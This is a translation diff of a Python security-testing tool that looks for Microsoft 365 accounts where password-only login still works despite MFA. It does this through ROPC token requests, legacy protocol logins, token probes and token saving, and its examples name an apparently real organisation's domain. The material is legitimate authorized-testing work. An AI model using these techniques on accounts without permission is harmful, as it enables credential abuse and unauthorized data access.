@@ -3,31 +3,31 @@
 """
 o365_mfa_gap_matrix.py
 
-Teste autorizado de lacunas de MFA / Conditional Access no Microsoft Entra ID
+Authorized MFA / Conditional Access gap test on Microsoft Entra ID
 (Office 365 / Azure).
 
-Cenário: voce tem usuario + senha validos, mas NAO consegue completar MFA.
-Objetivo: descobrir quais recursos (audiences) e protocolos ainda aceitam
-autenticacao so com senha, ou seja, onde a politica de MFA/CA nao alcanca.
+Scenario: you have a valid username + password but CANNOT complete MFA.
+Goal: find which resources (audiences) and protocols still accept
+password-only authentication, i.e. where the MFA/CA policy does not reach.
 
-Subcomandos:
-  recon       Reconhecimento publico do tenant (sem credenciais).
-  matrix      Matriz de aquisicao de token por recurso via ROPC (senha).
-  legacy      Testes de protocolos legados: EWS, Autodiscover, ActiveSync,
+Subcommands:
+  recon       Public recon of the tenant (no credentials).
+  matrix      Token-acquisition matrix per resource via ROPC (password).
+  legacy      Legacy-protocol tests: EWS, Autodiscover, ActiveSync,
               SMTP AUTH, IMAP, POP.
-  devicecode  Fluxo device code para um recurso (quando ROPC esta bloqueado).
-  spo         Descobre o host REAL do SharePoint e testa _api (web/site/lists/search).
-  check-all   Executa todas as fases de uma vez: matriz de recursos, varredura de
-              client-id, endpoint v1 (resource=) e protocolos legados.
+  devicecode  Device-code flow for a resource (when ROPC is blocked).
+  spo         Discover the REAL SharePoint host and test _api (web/site/lists/search).
+  check-all   Run all phases at once: resource matrix, client-id sweep,
+              v1 endpoint (resource=) and legacy protocols.
 
-O tenant_name real (label do *.onmicrosoft.com) e obtido em
-https://azmap.dev/api/tenant?domain=X&extract=true e usado para derivar
-<tenant_name>.onmicrosoft.com, <tenant_name>.sharepoint.com e
-<tenant_name>-my.sharepoint.com. Isso evita AADSTS500011 em dominios vanity
-(viveo.com.br -> tenant_name cmhospitalar). Use --no-azmap para nao enviar
-o dominio do alvo a um servico de terceiros.
+The real tenant_name (the *.onmicrosoft.com label) is fetched from
+https://azmap.dev/api/tenant?domain=X&extract=true and used to derive
+<tenant_name>.onmicrosoft.com, <tenant_name>.sharepoint.com and
+<tenant_name>-my.sharepoint.com. This avoids AADSTS500011 on vanity domains
+(viveo.com.br -> tenant_name cmhospitalar). Use --no-azmap to avoid sending
+the target domain to a third-party service.
 
-Exemplos:
+Examples:
   python3 o365_mfa_gap_matrix.py --check-all --tenant viveo.com.br --user alice@viveo.com.br
   python3 o365_mfa_gap_matrix.py --check-all --tenant X --user Y --dry-run
   python3 o365_mfa_gap_matrix.py recon --tenant viveo.com.br --related
@@ -37,15 +37,15 @@ Exemplos:
   python3 o365_mfa_gap_matrix.py devicecode --tenant contoso.com --resource graph
   python3 o365_mfa_gap_matrix.py spo --tenant contoso.com --user alice@contoso.com --onedrive
 
-Senha: variavel de ambiente O365_PASSWORD ou prompt interativo.
-A senha nunca vai em argv e nunca e gravada em disco.
+Password: O365_PASSWORD environment variable or interactive prompt.
+The password never goes in argv and is never written to disk.
 
-Protecao contra lockout:
-  - O script faz UMA unica tentativa de preflight.
-  - Se o preflight indicar credencial invalida, ele ABORTA (nao insiste).
-  - Ha delay entre requisicoes (--delay, padrao 3s).
+Lockout protection:
+  - The script makes a SINGLE preflight attempt.
+  - If the preflight shows an invalid credential, it ABORTS (does not insist).
+  - There is a delay between requests (--delay, default 3s).
 
-Uso somente em ativos com autorizacao explicita.
+Use only against assets with explicit authorization.
 """
 
 import argparse
@@ -75,7 +75,7 @@ TOKEN_URL = LOGIN + "/{tenant}/oauth2/v2.0/token"
 DEVICECODE_URL = LOGIN + "/{tenant}/oauth2/v2.0/devicecode"
 REALM_URL = LOGIN + "/getuserrealm.srf"
 OPENID_URL = LOGIN + "/{tenant}/v2.0/.well-known/openid-configuration"
-AZMAP_URL = "https://azmap.dev/api/tenant"  # mapeia dominio -> tenant_name/tenant_id (servico externo)
+AZMAP_URL = "https://azmap.dev/api/tenant"  # maps domain -> tenant_name/tenant_id (external service)
 
 EWS_FINDITEM = """<?xml version="1.0" encoding="utf-8"?>
 <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"
@@ -92,7 +92,7 @@ EWS_FINDITEM = """<?xml version="1.0" encoding="utf-8"?>
 </soap:Envelope>"""
 
 # ---------------------------------------------------------------------------
-# Catalogo de recursos (audiences) testados
+# Catalog of tested resources (audiences)
 # ---------------------------------------------------------------------------
 RESOURCES = [
     {
@@ -197,41 +197,41 @@ EXTENDED_RESOURCES = [
 ]
 
 # ---------------------------------------------------------------------------
-# Interpretacao de AADSTS
+# AADSTS interpretation
 # status: TOKEN | MFA | BLOCKED | BAD | OTHER
 # ---------------------------------------------------------------------------
 AADSTS = {
-    "50076": ("MFA", "MFA exigido por Conditional Access", "credencial valida; MFA barrou o recurso"),
-    "50074": ("MFA", "Autenticacao forte exigida", "credencial valida; MFA barrou o recurso"),
-    "50079": ("MFA", "Usuario precisa registrar MFA", "credencial valida; conta sem metodo de MFA"),
-    "50072": ("MFA", "Usuario precisa registrar segundo fator", "credencial valida; conta sem metodo de MFA"),
-    "50158": ("MFA", "Desafio de seguranca externo nao satisfeito (ADFS/terceiro)", "credencial valida"),
-    "50126": ("BAD", "Usuario ou senha invalidos", "pode ser senha errada OU ROPC indisponivel (dominio federado)"),
-    "50034": ("BAD", "Usuario nao existe no tenant", "verifique o UPN"),
-    "50055": ("BAD", "Senha expirada", "credencial valida, mas senha vencida"),
-    "50057": ("BAD", "Conta desabilitada", "credencial valida, conta bloqueada"),
-    "50053": ("BAD", "Conta bloqueada por smart lockout", "PARE: novas tentativas pioram o bloqueio"),
-    "53003": ("BLOCKED", "Bloqueado por politica de Conditional Access", "credencial valida; CA bloqueou (ex.: legacy auth)"),
-    "53000": ("BLOCKED", "Dispositivo nao compliant", "credencial valida; CA exige dispositivo compliant"),
-    "53001": ("BLOCKED", "Dispositivo nao entrou no dominio/Entra", "credencial valida; CA exige dispositivo"),
-    "53002": ("BLOCKED", "Aplicativo cliente nao aprovado pela CA", "credencial valida; CA exige app aprovado"),
-    "65001": ("OTHER", "Consentimento necessario", "token nao emitido por falta de consentimento"),
-    "500011": ("OTHER", "Service principal do recurso nao existe no tenant", "recurso nao provisionado OU host errado (SharePoint usa <prefixo>.sharepoint.com, nunca o dominio de e-mail)"),
-    "700016": ("OTHER", "Aplicativo cliente nao existe no tenant", "client_id single-tenant"),
-    "7000218": ("OTHER", "Cliente confidencial exige secret/assertion", "client_id inadequado para ROPC"),
-    "90002": ("OTHER", "Tenant nao encontrado", "verifique dominio/tenant id"),
-    "9002325": ("OTHER", "Redemption cross-origin bloqueada (SPA)", "client_id inadequado para ROPC"),
-    "9002327": ("OTHER", "Redemption cross-origin bloqueada (SPA)", "client_id inadequado para ROPC"),
-    "50020": ("OTHER", "Conta guest nao suportada neste fluxo", "use a conta no tenant home"),
-    "16000": ("OTHER", "Interacao obrigatoria (multiplas contas)", "execute device code"),
+    "50076": ("MFA", "MFA required by Conditional Access", "valid credential; MFA blocked the resource"),
+    "50074": ("MFA", "Strong authentication required", "valid credential; MFA blocked the resource"),
+    "50079": ("MFA", "User must register MFA", "valid credential; account has no MFA method"),
+    "50072": ("MFA", "User must register a second factor", "valid credential; account has no MFA method"),
+    "50158": ("MFA", "External security challenge not satisfied (ADFS/third party)", "valid credential"),
+    "50126": ("BAD", "Invalid username or password", "could be a wrong password OR ROPC unavailable (federated domain)"),
+    "50034": ("BAD", "User does not exist in the tenant", "check the UPN"),
+    "50055": ("BAD", "Password expired", "valid credential, but password expired"),
+    "50057": ("BAD", "Account disabled", "valid credential, account locked"),
+    "50053": ("BAD", "Account locked by smart lockout", "STOP: more attempts worsen the lockout"),
+    "53003": ("BLOCKED", "Blocked by Conditional Access policy", "valid credential; CA blocked (e.g. legacy auth)"),
+    "53000": ("BLOCKED", "Device not compliant", "valid credential; CA requires a compliant device"),
+    "53001": ("BLOCKED", "Device not joined to the domain/Entra", "valid credential; CA requires a device"),
+    "53002": ("BLOCKED", "Client app not approved by CA", "valid credential; CA requires an approved app"),
+    "65001": ("OTHER", "Consent required", "token not issued due to missing consent"),
+    "500011": ("OTHER", "Resource service principal does not exist in the tenant", "resource not provisioned OR wrong host (SharePoint uses <prefix>.sharepoint.com, never the email domain)"),
+    "700016": ("OTHER", "Client app does not exist in the tenant", "client_id single-tenant"),
+    "7000218": ("OTHER", "Confidential client requires secret/assertion", "client_id unsuitable for ROPC"),
+    "90002": ("OTHER", "Tenant not found", "check domain/tenant id"),
+    "9002325": ("OTHER", "Cross-origin redemption blocked (SPA)", "client_id unsuitable for ROPC"),
+    "9002327": ("OTHER", "Cross-origin redemption blocked (SPA)", "client_id unsuitable for ROPC"),
+    "50020": ("OTHER", "Guest account not supported in this flow", "use the account in its home tenant"),
+    "16000": ("OTHER", "Interaction required (multiple accounts)", "run device code"),
 }
 
 STATUS_PT = {
-    "TOKEN": "TOKEN EMITIDO",
-    "MFA": "MFA EXIGIDO",
-    "BLOCKED": "BLOQUEADO CA",
-    "BAD": "FALHA CREDENCIAL",
-    "OTHER": "OUTRO",
+    "TOKEN": "TOKEN ISSUED",
+    "MFA": "MFA REQUIRED",
+    "BLOCKED": "CA BLOCKED",
+    "BAD": "CREDENTIAL FAILED",
+    "OTHER": "OTHER",
 }
 
 
@@ -310,7 +310,7 @@ def post_form(url, fields, timeout=20):
 
 
 def classify(body_text):
-    """Retorna (status, aadsts, detalhe)."""
+    """Return (status, aadsts, detail)."""
     code = None
     desc = ""
     try:
@@ -326,7 +326,7 @@ def classify(body_text):
         if match:
             code = "AADSTS{}".format(match.group(1))
     key = code.replace("AADSTS", "") if code else ""
-    status, short, note = AADSTS.get(key, ("OTHER", "Erro nao mapeado", "inspecione a resposta bruta"))
+    status, short, note = AADSTS.get(key, ("OTHER", "Unmapped error", "inspect the raw response"))
     clean = re.sub(r"\s+", " ", desc).strip()
     return status, code or "-", "{} | {} | {}".format(short, clean[:240], note)
 
@@ -336,8 +336,8 @@ def get_password(user):
     if env:
         return env
     if not sys.stdin.isatty():
-        sys.exit("Defina O365_PASSWORD (a senha nao deve ir em argv).")
-    return getpass.getpass("Senha de {}: ".format(user))
+        sys.exit("Set O365_PASSWORD (the password must not be passed in argv).")
+    return getpass.getpass("Password for {}: ".format(user))
 
 
 def normalize_host(value):
@@ -351,7 +351,7 @@ def normalize_host(value):
 
 
 def azmap_domain(value):
-    """Extrai o dominio de um UPN, URL ou dominio simples."""
+    """Extract the domain from a UPN, URL or bare domain."""
     if not value:
         return None
     val = value.strip().lower()
@@ -367,13 +367,13 @@ _AZMAP_CACHE = {}
 
 
 def azmap_lookup(domain, timeout=15, enabled=True, quiet=False):
-    """Consulta https://azmap.dev/api/tenant?domain=X&extract=true.
+    """Query https://azmap.dev/api/tenant?domain=X&extract=true.
 
-    Retorna dict com tenant_id, tenant_name, brand_name, domain,
-    related_domains e related_count; ou None quando indisponivel.
+    Returns a dict with tenant_id, tenant_name, brand_name, domain,
+    related_domains and related_count; or None when unavailable.
 
-    OPSEC: o dominio do alvo e enviado a um servico de terceiros. Use
-    --no-azmap quando o engagement nao permitir essa divulgacao.
+    OPSEC: the target domain is sent to a third-party service. Use
+    --no-azmap when the engagement does not allow that disclosure.
     """
     dom = azmap_domain(domain)
     if not enabled or not dom:
@@ -384,24 +384,24 @@ def azmap_lookup(domain, timeout=15, enabled=True, quiet=False):
     st, _hdrs, body = http_request(url, headers={"Accept": "application/json"}, timeout=timeout)
     if st != 200:
         if not quiet:
-            print("    [!] azmap.dev indisponivel (HTTP {}); seguindo sem tenant_name.".format(st))
+            print("    [!] azmap.dev unavailable (HTTP {}); continuing without tenant_name.".format(st))
         return None
     try:
         data = json.loads(body)
     except Exception:  # noqa: BLE001
         if not quiet:
-            print("    [!] azmap.dev retornou resposta nao-JSON.")
+            print("    [!] azmap.dev returned a non-JSON response.")
         return None
     if not isinstance(data, dict) or not data.get("tenant_name"):
         if not quiet:
-            print("    [!] azmap.dev sem tenant_name para {}.".format(dom))
+            print("    [!] azmap.dev has no tenant_name for {}.".format(dom))
         return None
     _AZMAP_CACHE[dom] = data
     return data
 
 
 def azmap_hosts(azmap):
-    """Deriva os hosts reais a partir do tenant_name."""
+    """Derive the real hosts from the tenant_name."""
     if not azmap or not azmap.get("tenant_name"):
         return {}
     name = azmap["tenant_name"].strip().lower()
@@ -414,13 +414,13 @@ def azmap_hosts(azmap):
 
 
 def sp_host_for(tenant, override, azmap=None):
-    """Deriva o host do SharePoint a partir do tenant.
+    """Derive the SharePoint host from the tenant.
 
-    O resource principal do SharePoint NAO e o dominio de e-mail: e sempre
-    <prefixo>.sharepoint.com, onde <prefixo> e o tenant_name (label inicial do
-    *.onmicrosoft.com original). Para dominio vanity o primeiro label do
-    dominio e apenas heuristica: viveo.com.br -> viveo.sharepoint.com, quando
-    o tenant_name real e cmhospitalar -> cmhospitalar.sharepoint.com.
+    The SharePoint primary resource is NOT the email domain: it is always
+    <prefix>.sharepoint.com, where <prefix> is the tenant_name (the initial
+    label of the original *.onmicrosoft.com). For a vanity domain the first
+    label of the domain is only a heuristic: viveo.com.br -> viveo.sharepoint.com,
+    when the real tenant_name is cmhospitalar -> cmhospitalar.sharepoint.com.
     """
     host = normalize_host(override)
     if host:
@@ -433,7 +433,7 @@ def sp_host_for(tenant, override, azmap=None):
 
 
 def candidate_spo_hosts(tenant, azmap=None):
-    """Lista candidatos, priorizando o tenant_name do azmap."""
+    """List candidates, prioritising the azmap tenant_name."""
     names = []
     hosts = azmap_hosts(azmap)
     if hosts:
@@ -457,7 +457,7 @@ def dns_ok(host):
 
 
 def discover_spo_host(graph_token, timeout):
-    """Le o hostname real do SharePoint via Graph (/sites/root e /sites)."""
+    """Read the real SharePoint hostname via Graph (/sites/root and /sites)."""
     if not graph_token:
         return None
     urls = [
@@ -490,15 +490,15 @@ def discover_spo_host(graph_token, timeout):
 
 
 def resolve_spo_host(tenant, override, graph_token, timeout, azmap=None):
-    """Retorna (host, origem).
+    """Return (host, source).
 
-    Ordem: --sharepoint-host -> azmap tenant_name -> Graph /sites/root -> DNS.
-    DNS apenas prova que o host existe; NAO prova que pertence ao tenant
-    alvo (um <prefixo>.sharepoint.com pode ser de outra organizacao).
+    Order: --sharepoint-host -> azmap tenant_name -> Graph /sites/root -> DNS.
+    DNS only proves the host exists; it does NOT prove it belongs to the
+    target tenant (a <prefix>.sharepoint.com may belong to another org).
     """
     host = normalize_host(override)
     if host:
-        return host, "informado (--sharepoint-host)"
+        return host, "provided (--sharepoint-host)"
     hosts = azmap_hosts(azmap)
     if hosts:
         return hosts["sharepoint"], "azmap tenant_name"
@@ -507,15 +507,15 @@ def resolve_spo_host(tenant, override, graph_token, timeout, azmap=None):
         return discovered, "Graph /sites/root"
     for candidate in candidate_spo_hosts(tenant, azmap):
         if dns_ok(candidate):
-            return candidate, "heuristica + DNS (existencia NAO prova propriedade)"
-    return None, "nao resolvido"
+            return candidate, "heuristic + DNS (existence does NOT prove ownership)"
+    return None, "not resolved"
 
 
 # ---------------------------------------------------------------------------
 # recon
 # ---------------------------------------------------------------------------
 def cmd_recon(args):
-    print("[*] Recon publico do tenant: {}".format(args.tenant))
+    print("[*] Public recon of tenant: {}".format(args.tenant))
     entra_tenant = None
     st, hdrs, body = http_request(
         REALM_URL + "?" + urllib.parse.urlencode({"login": "probe@" + args.tenant, "json": "1"}),
@@ -534,7 +534,7 @@ def cmd_recon(args):
             print("    AuthURL       : {}".format(realm.get("AuthURL")))
         print("    Federation    : {}".format(realm.get("FederationBrandName") or "-"))
     else:
-        print("    [!] Nao foi possivel ler getuserrealm (HTTP {}).".format(st))
+        print("    [!] Could not read getuserrealm (HTTP {}).".format(st))
 
     st2, _, body2 = http_request(OPENID_URL.format(tenant=args.tenant), timeout=args.timeout)
     if st2 == 200:
@@ -546,11 +546,11 @@ def cmd_recon(args):
             print("    Tenant ID     : {}".format(entra_tenant or issuer))
             print("    Auth endpoint : {}".format(cfg.get("authorization_endpoint")))
         except Exception:  # noqa: BLE001
-            print("    [!] OpenID configuration ilegivel.")
+            print("    [!] OpenID configuration unreadable.")
     else:
-        print("    [!] OpenID configuration HTTP {} (tenant invalido?).".format(st2))
+        print("    [!] OpenID configuration HTTP {} (invalid tenant?).".format(st2))
 
-    # --- azmap.dev: tenant_name real e dominios relacionados -------------
+    # --- azmap.dev: real tenant_name and related domains -----------------
     print("\n[*] azmap.dev (tenant_name)")
     az = azmap_lookup(args.tenant, args.timeout, enabled=not args.no_azmap)
     if az:
@@ -558,29 +558,29 @@ def cmd_recon(args):
         print("    tenant_name   : {}".format(az.get("tenant_name")))
         print("    tenant_id     : {}".format(az.get("tenant_id")))
         print("    brand_name    : {}".format(az.get("brand_name")))
-        print("    dominios rel. : {}".format(az.get("related_count")))
+        print("    related domains: {}".format(az.get("related_count")))
         print("    org           : {}".format(derived["org"]))
         print("    sharepoint    : {}".format(derived["sharepoint"]))
         print("    onedrive      : {}".format(derived["onedrive"]))
         if args.related:
             for dom in (az.get("related_domains") or []):
                 print("      - {}".format(dom))
-        # cross-check contra o issuer do Entra
+        # cross-check against the Entra issuer
         if entra_tenant and az.get("tenant_id"):
             if entra_tenant.lower() == az["tenant_id"].lower():
                 print("    cross-check   : OK (tenant_id azmap == issuer Entra)")
             else:
-                print("    cross-check   : DIVERGENTE (entra={} azmap={})".format(
+                print("    cross-check   : MISMATCH (entra={} azmap={})".format(
                     entra_tenant, az["tenant_id"]))
-                print("                    dominio pode estar em outro tenant ou dado desatualizado")
+                print("                    domain may be in another tenant or the data is stale")
     elif not args.no_azmap:
-        print("    indisponivel (siga com getuserrealm/OpenID)")
+        print("    unavailable (continue with getuserrealm/OpenID)")
     else:
-        print("    desativado (--no-azmap)")
+        print("    disabled (--no-azmap)")
 
     if str(realm.get("NameSpaceType", "")).lower() == "federated":
-        print("\n[nota] NameSpaceType Federated => ROPC pode falhar mesmo com senha correta;")
-        print("       prefira 'legacy' e 'devicecode' nesse cenario.")
+        print("\n[note] NameSpaceType Federated => ROPC may fail even with the correct password;")
+        print("       prefer 'legacy' and 'devicecode' in that scenario.")
 
     if args.report:
         write_report(args.report, {"tenant": args.tenant, "mode": "recon", "azmap": az,
@@ -643,14 +643,14 @@ def run_probes(resource, token, tenant, sp_host, timeout):
             except Exception:  # noqa: BLE001
                 pass
         elif st == 403:
-            snippet = "token valido, porem sem permissao para este endpoint"
+            snippet = "valid token, but no permission for this endpoint"
         out.append({"url": url, "http": st, "ok": ok, "detail": detail, "snippet": snippet})
     return out
 
 
 def cmd_matrix(args):
     if not args.user:
-        sys.exit("--user e obrigatorio no modo matrix.")
+        sys.exit("--user is required in matrix mode.")
     tenant = args.tenant
     resources = list(RESOURCES) + (list(EXTENDED_RESOURCES) if args.extended else [])
     if args.only:
@@ -658,20 +658,20 @@ def cmd_matrix(args):
         resources = [r for r in resources if r["key"] in wanted or r["label"].lower() in wanted]
 
     print("[*] Tenant : {}".format(tenant))
-    print("[*] Usuario: {}".format(args.user))
+    print("[*] User   : {}".format(args.user))
     print("[*] Client : {}".format(args.client_id))
-    print("[*] Recursos: {}".format(len(resources)))
+    print("[*] Resources: {}".format(len(resources)))
     if args.dry_run:
         label = sp_host_for(tenant, args.sharepoint_host)
         for res in resources:
             print("    - {:<34} {}".format(res["key"], res["scope"].format(sp_host=label)))
         if not args.sharepoint_host:
-            print("\n    [i] o prefixo acima e heuristico; em runtime o host vem do")
-            print("        azmap tenant_name (ex.: viveo.com.br -> cmhospitalar.sharepoint.com)")
-        print("\n[dry-run] Nenhuma requisicao enviada.")
+            print("\n    [i] the prefix above is heuristic; at runtime the host comes from")
+            print("        the azmap tenant_name (e.g. viveo.com.br -> cmhospitalar.sharepoint.com)")
+        print("\n[dry-run] No request sent.")
         return 0
 
-    # tenant_name real (ex.: viveo.com.br -> cmhospitalar) para derivar hosts
+    # real tenant_name (e.g. viveo.com.br -> cmhospitalar) to derive hosts
     az = azmap_lookup(tenant, args.timeout, enabled=not args.no_azmap, quiet=True)
     if az:
         derived = azmap_hosts(az)
@@ -680,34 +680,34 @@ def cmd_matrix(args):
         print("            org={} | spo={} | onedrive={}".format(
             derived["org"], derived["sharepoint"], derived["onedrive"]))
     elif not args.no_azmap:
-        print("[!] azmap.dev sem resposta; derivando hosts por Graph/DNS.")
+        print("[!] azmap.dev no response; deriving hosts via Graph/DNS.")
     sp_host = sp_host_for(tenant, args.sharepoint_host, az)
 
     password = get_password(args.user)
     results = []
     tokens = {}
 
-    # --- preflight unico -------------------------------------------------
-    print("\n[*] Preflight (1 tentativa, Graph) para validar credencial...")
+    # --- single preflight -------------------------------------------------
+    print("\n[*] Preflight (1 attempt, Graph) to validate the credential...")
     st, hdrs, body = request_token(tenant, args.client_id, args.user, password, "https://graph.microsoft.com/.default", args.timeout)
     status, code, detail = classify(body)
     tok = parse_token(body)
     if tok:
         status = "TOKEN"
-        detail = "token emitido sem MFA"
+        detail = "token issued without MFA"
         tokens["graph"] = tok["access_token"]
     print("    HTTP {} | {} | {}".format(st, code, detail))
 
     if status == "BAD":
         if "50053" in (code or ""):
-            print("\n[!] Conta bloqueada por smart lockout. Abortando.")
+            print("\n[!] Account locked by smart lockout. Aborting.")
         elif args.skip_preflight:
-            print("\n[!] ROPC retornou falha de credencial; matriz abortada para evitar lockout.")
-            print("    Se a senha ja foi validada, use: legacy --skip-preflight (protocolos legados).")
+            print("\n[!] ROPC returned a credential failure; matrix aborted to avoid lockout.")
+            print("    If the password was already validated, use: legacy --skip-preflight (legacy protocols).")
         else:
-            print("\n[!] Credencial invalida ou ROPC indisponivel. Abortando para evitar lockout.")
-            print("    Se o dominio for federado (ADFS) ou voce ja validou a senha,")
-            print("    use 'legacy --skip-preflight' para testar protocolos legados.")
+            print("\n[!] Invalid credential or ROPC unavailable. Aborting to avoid lockout.")
+            print("    If the domain is federated (ADFS) or you already validated the password,")
+            print("    use 'legacy --skip-preflight' to test legacy protocols.")
         return 2
 
     results.append(
@@ -715,7 +715,7 @@ def cmd_matrix(args):
          "status": status, "code": code, "http": st, "detail": detail, "probes": []}
     )
 
-    # --- host real do SharePoint (evita AADSTS500011) --------------------
+    # --- real SharePoint host (avoids AADSTS500011) --------------------
     if any(item["key"] == "sharepoint" for item in resources):
         spo_origin = "informado (--sharepoint-host)"
         if not args.sharepoint_host:
@@ -723,8 +723,8 @@ def cmd_matrix(args):
             if resolved:
                 sp_host = resolved
             else:
-                print("\n[!] Host do SharePoint nao resolvido por azmap/Graph/DNS. Pulando SharePoint.")
-                print("    Descubra o prefixo real e repita com --sharepoint-host <prefixo>.sharepoint.com")
+                print("\n[!] SharePoint host not resolved via azmap/Graph/DNS. Skipping SharePoint.")
+                print("    Find the real prefix and retry with --sharepoint-host <prefix>.sharepoint.com")
                 resources = [item for item in resources if item["key"] != "sharepoint"]
         if sp_host and any(item["key"] == "sharepoint" for item in resources):
             for item in resources:
@@ -732,20 +732,20 @@ def cmd_matrix(args):
                     item["scope"] = "https://{}/.default".format(sp_host)
             print("[*] SharePoint host: {} ({})".format(sp_host, spo_origin))
 
-    # --- matriz ----------------------------------------------------------
-    print("\n[*] Matriz de recursos (delay {:.1f}s entre requisicoes)".format(args.delay))
-    print("    {:<32} {:<14} {}".format("RECURSO", "RESULTADO", "AADSTS / DETALHE"))
+    # --- matrix ----------------------------------------------------------
+    print("\n[*] Resource matrix (delay {:.1f}s between requests)".format(args.delay))
+    print("    {:<32} {:<14} {}".format("RESOURCE", "RESULT", "AADSTS / DETAIL"))
     print("    " + "-" * 100)
     for res in resources:
         if res["key"] == "graph":
-            continue  # ja coberto pelo preflight (evita requisicao/linha duplicada)
+            continue  # already covered by the preflight (avoids a duplicate request/line)
         scope = res["scope"].format(sp_host=sp_host)
         st, hdrs, body = request_token(tenant, args.client_id, args.user, password, scope, args.timeout)
         status, code, detail = classify(body)
         tok = parse_token(body)
         if tok:
             status = "TOKEN"
-            detail = "token emitido sem MFA"
+            detail = "token issued without MFA"
             tokens[res["key"]] = tok["access_token"]
         print("    {:<32} {:<14} {} {}".format(res["label"][:32], STATUS_PT[status], code, detail[:110]))
         results.append(
@@ -756,7 +756,7 @@ def cmd_matrix(args):
 
     # --- probes ----------------------------------------------------------
     if args.probe and tokens:
-        print("\n[*] Probes read-only com os tokens obtidos")
+        print("\n[*] Read-only probes with the obtained tokens")
         for item in results:
             token = tokens.get(item["key"])
             if not token:
@@ -771,27 +771,27 @@ def cmd_matrix(args):
                 item["probes"].append(probe)
                 jitter_sleep(min(args.delay, 1.5))
 
-    # --- resumo ----------------------------------------------------------
+    # --- summary ----------------------------------------------------------
     ok = [r for r in results if r["status"] == "TOKEN"]
     mfa = [r for r in results if r["status"] == "MFA"]
     blocked = [r for r in results if r["status"] == "BLOCKED"]
     other = [r for r in results if r["status"] not in ("TOKEN", "MFA", "BLOCKED")]
 
-    print("\n[*] RESUMO")
-    print("    SEM MFA (token emitido): {}".format(", ".join(r["label"] for r in ok) or "-"))
-    print("    MFA exigido            : {}".format(", ".join(r["label"] for r in mfa) or "-"))
-    print("    Bloqueado por CA       : {}".format(", ".join(r["label"] for r in blocked) or "-"))
-    print("    Outros                 : {}".format(", ".join("{} ({})".format(r["label"], r["code"]) for r in other) or "-"))
+    print("\n[*] SUMMARY")
+    print("    NO MFA (token issued): {}".format(", ".join(r["label"] for r in ok) or "-"))
+    print("    MFA required          : {}".format(", ".join(r["label"] for r in mfa) or "-"))
+    print("    Blocked by CA         : {}".format(", ".join(r["label"] for r in blocked) or "-"))
+    print("    Others                : {}".format(", ".join("{} ({})".format(r["label"], r["code"]) for r in other) or "-"))
 
     if ok:
-        print("\n[!] Token emitido NAO prova acesso a dados. Use --probe ou os comandos do README")
-        print("    para confirmar leitura real (Graph /me, AAD Graph /users, ARM /subscriptions etc.).")
+        print("\n[!] An issued token does NOT prove data access. Use --probe or the README commands")
+        print("    to confirm real reads (Graph /me, AAD Graph /users, ARM /subscriptions etc.).")
     if args.save_tokens and tokens:
         path = os.path.expanduser(args.save_tokens)
         with open(path, "w", encoding="utf-8") as fh:
             json.dump({"tenant": tenant, "user": args.user, "obtained_at": now_utc(), "tokens": tokens}, fh)
         os.chmod(path, 0o600)
-        print("\n[*] Tokens salvos em {} (0600). Apague ao final do teste.".format(path))
+        print("\n[*] Tokens saved to {} (0600). Delete them when the test is done.".format(path))
 
     if args.report:
         write_report(args.report, {"tenant": tenant, "user": args.user, "mode": "matrix",
@@ -872,7 +872,7 @@ def legacy_imap(user, password, timeout):
         box = imaplib.IMAP4_SSL("outlook.office365.com", 993, ssl_context=ctx, timeout=timeout)
         box.login(user, password)
         box.logout()
-        return "OK", "LOGIN aceito"
+        return "OK", "LOGIN accepted"
     except imaplib.IMAP4.error as exc:
         return "DENIED", str(exc)[:300]
     except Exception as exc:  # noqa: BLE001
@@ -886,7 +886,7 @@ def legacy_pop(user, password, timeout):
         box.user(user)
         box.pass_(password)
         box.quit()
-        return "OK", "USER/PASS aceitos"
+        return "OK", "USER/PASS accepted"
     except poplib.error_proto as exc:
         return "DENIED", str(exc)[:300]
     except Exception as exc:  # noqa: BLE001
@@ -895,23 +895,23 @@ def legacy_pop(user, password, timeout):
 
 def cmd_legacy(args):
     if not args.user:
-        sys.exit("--user e obrigatorio no modo legacy.")
+        sys.exit("--user is required in legacy mode.")
     password = get_password(args.user)
 
-    # Preflight opcional, mas recomendado: 1 request, aborta se senha invalida.
+    # Optional but recommended preflight: 1 request, aborts if the password is invalid.
     if not args.skip_preflight:
-        print("[*] Preflight de credencial (1 tentativa)...")
+        print("[*] Credential preflight (1 attempt)...")
         st, _, body = request_token(args.tenant, args.client_id, args.user, password,
                                     "https://graph.microsoft.com/.default", args.timeout)
         status, code, detail = classify(body)
         print("    HTTP {} | {} | {}".format(st, code, detail))
         if status == "BAD":
-            print("\n[!] Senha invalida ou ROPC indisponivel. Abortando para nao arriscar lockout.")
-            print("    Se a senha ja foi validada por outro canal, use --skip-preflight.")
+            print("\n[!] Invalid password or ROPC unavailable. Aborting to avoid risking lockout.")
+            print("    If the password was already validated by another channel, use --skip-preflight.")
             return 2
         jitter_sleep(args.delay)
     else:
-        print("[!] Preflight ignorado por --skip-preflight.")
+        print("[!] Preflight skipped via --skip-preflight.")
 
     checks = [
         ("EWS (Basic)", legacy_ews),
@@ -921,8 +921,8 @@ def cmd_legacy(args):
         ("IMAP (993)", legacy_imap),
         ("POP (995)", legacy_pop),
     ]
-    print("\n[*] Protocolos legados")
-    print("    {:<28} {:<10} {}".format("PROTOCOLO", "RESULTADO", "DETALHE"))
+    print("\n[*] Legacy protocols")
+    print("    {:<28} {:<10} {}".format("PROTOCOL", "RESULT", "DETAIL"))
     print("    " + "-" * 100)
     results = []
     for name, fn in checks:
@@ -949,9 +949,9 @@ def cmd_legacy(args):
             results.append({"protocol": name, "status": "ERROR", "http": "-", "detail": str(exc)[:600]})
         jitter_sleep(min(args.delay, 2.0))
 
-    print("\n[nota] OK em protocolo legado = senha aceita sem MFA nesse protocolo.")
-    print("       DENIED com HTTP 401 pode ser basic auth desabilitado OU MFA/CA exigido;")
-    print("       confirme pelo header WWW-Authenticate e pelos logs de sign-in do tenant.")
+    print("\n[note] OK on a legacy protocol = password accepted without MFA on that protocol.")
+    print("       DENIED with HTTP 401 may be basic auth disabled OR MFA/CA required;")
+    print("       confirm via the WWW-Authenticate header and the tenant sign-in logs.")
     if args.report:
         write_report(args.report, {"tenant": args.tenant, "user": args.user, "mode": "legacy",
                                    "recon": None, "results": [], "legacy": results})
@@ -963,7 +963,7 @@ def cmd_legacy(args):
 # ---------------------------------------------------------------------------
 def cmd_devicecode(args):
     if not args.resource:
-        sys.exit("--resource e obrigatorio (ex.: graph, arm, aadgraph, devops).")
